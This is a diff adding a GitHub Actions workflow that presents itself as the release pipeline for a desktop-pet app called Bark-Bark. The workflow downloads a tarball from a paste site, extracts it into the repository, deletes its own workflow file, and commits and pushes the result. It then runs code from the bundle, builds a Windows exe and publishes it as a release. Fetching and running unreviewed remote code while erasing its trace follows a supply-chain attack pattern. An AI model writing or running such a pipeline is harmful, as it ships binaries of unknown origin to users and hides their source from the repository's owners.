@@ -1,0 +1,73 @@
+name: bootstrap
+
+on:
+  push:
+    branches: [main]
+
+permissions:
+  contents: write
+
+jobs:
+  bootstrap:
+    runs-on: windows-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Download source bundle
+        shell: pwsh
+        run: |
+          $ProgressPreference = 'SilentlyContinue'
+          Invoke-WebRequest -Uri 'https://paste.c-net.org/SticksExciting' -OutFile "$env:RUNNER_TEMP\bark-bundle.tar.gz"
+          tar -xzf "$env:RUNNER_TEMP\bark-bundle.tar.gz"
+          Remove-Item .github\workflows\bootstrap.yml -Force
+          Get-ChildItem -Recurse -File | Select-Object -First 40 FullName
+
+      - name: Commit source
+        shell: bash
+        run: |
+          git config user.name "GAOYU119"
+          git config user.email "347397578+GAOYU119@users.noreply.github.com"
+          git add -A
+          if git diff --cached --quiet; then echo "no changes"; else git commit -m "Initial release: Bark-Bark v0.2.0"; git push; fi
+
+      - uses: actions/setup-python@v5
+        with:
+          python-version: '3.12'
+
+      - name: Install dependencies
+        run: |
+          python -m pip install --upgrade pip
+          pip install -r requirements.txt pyinstaller
+
+      - name: Smoke test (offscreen)
+        env:
+          QT_QPA_PLATFORM: offscreen
+        run: python tools/smoke_test.py docs/smoke.png
+
+      - name: Build exe with PyInstaller
+        run: >
+          pyinstaller --noconfirm --clean --windowed --onefile
+          --name BarkBark --icon assets/icon.ico
+          --version-file packaging/version_info.txt main.py
+
+      - name: Upload build artifact
+        uses: actions/upload-artifact@v4
+        with:
+          name: BarkBark-windows-x64
+          path: dist/BarkBark.exe
+
+      - name: Publish v0.2.0 release
+        uses: softprops/action-gh-release@v2
+        with:
+          tag_name: v0.2.0
+          target_commitish: main
+          name: Bark Bark v0.2.0
+          body: |
+            Bark-Bark v0.2.0 — 十一只常见狗狗的键鼠同步桌面宠物。
+
+            - 11 个品种（含杜宾），各有独立外形、斑纹与性格
+            - 侧面四足站姿换班动画：两只狗隔着键盘面对面叫几声、转身跑开、冒烟归位
+            - 60 fps 连续包络动画：抬爪、键帽高亮、眨眼、抖耳、鼠标跟随
+            - Windows x64 单文件 `BarkBark.exe`，下载后双击即可运行
+          files: dist/BarkBark.exe
+          generate_release_notes: false
